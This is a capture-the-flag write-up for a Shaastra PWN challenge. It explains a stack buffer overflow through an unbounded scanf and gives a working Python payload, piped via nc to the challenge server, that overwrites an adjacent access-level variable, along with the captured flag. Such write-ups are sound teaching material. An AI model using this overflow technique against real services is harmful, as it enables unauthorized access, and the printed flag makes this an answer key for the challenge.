@@ -1,1 +1,72 @@
+ERROR 404! — Shaastra CTF (PWN, 128 pts)
+We found an internal authentication gate, but every time we try to log in
+with our username, the server just throws an ERROR 404! and shuts us out.
+Apparently only an administrator with the right access level can retrieve
+the secret file.
 
+Flag: Shaastra{th3_c4k3_w4s_4_l13_but_th3_0v3rfl0w_w4s_r34l}
+
+
+The "username" prompt reads input with an unbounded scanf("%s", ...) into a
+stack buffer. Typing a long enough string overflows past the buffer into an
+adjacent "access level" integer right next to it. Set that integer to 1337
+(0x539) via the overflow and the program hands you flag.txt.
+
+How I solved it
+1. Look at the binary
+
+file err
+
+A 64-bit, not-stripped ELF with debug info — great, function names survive.
+
+2. Disassemble main and vuln
+
+objdump -d -M intel err --disassemble=main
+objdump -d -M intel err --disassemble=vuln
+
+main just calls vuln. Inside vuln:
+
+int access_level = 0;              // rbp-0x4
+char buf[76];                      // rbp-0x50 .. rbp-0x4 (76 bytes)
+
+printf("Enter your username: ");
+scanf("%s", buf);                  // <-- no size limit!
+
+if (access_level == 1337) {        // 0x539
+    FILE *f = fopen("flag.txt", "r");
+    fgets(..., 0x80, f);
+    printf("y0u'v3 g0t 1t ! Fl@g: %s\n", ...);
+} else {
+    puts("Error 404 !");
+}
+
+3. Spot the bug
+
+buf is 76 bytes and sits directly below access_level on the stack
+(rbp-0x50 through rbp-0x4). scanf("%s", ...) never checks length, so
+writing more than 76 bytes lets us keep writing straight into
+access_level.
+
+4. Build the payload
+
+- 76 bytes of padding to fill buf exactly.
+- 4 more bytes, the little-endian encoding of 1337 (0x539 → 39 05 00 00),
+  which land exactly on access_level.
+- A newline to end the %s read.
+python3 -c "
+import sys
+sys.stdout.buffer.write(b'A'*76 + b'\x39\x05\x00\x00' + b'\n')"
+
+5. Test locally, then hit the real service
+
+I ran the payload against the local err binary first (with a dummy
+flag.txt sitting next to it) to confirm the branch flips, then sent the
+same bytes to the live server:
+python3 -c "
+import sys
+sys.stdout.buffer.write(b'A'*76 + b'\x39\x05\x00\x00' + b'\n')" | nc 34.100.195.217 5001
+Output:
+Enter your username: y0u'v3 g0t 1t ! Fl@g: Shaastra{th3_c4k3_w4s_4_l13_but_th3_0v3rfl0w_w4s_r34l}
+
+Tools
+file, objdump, Python (payload crafting), nc
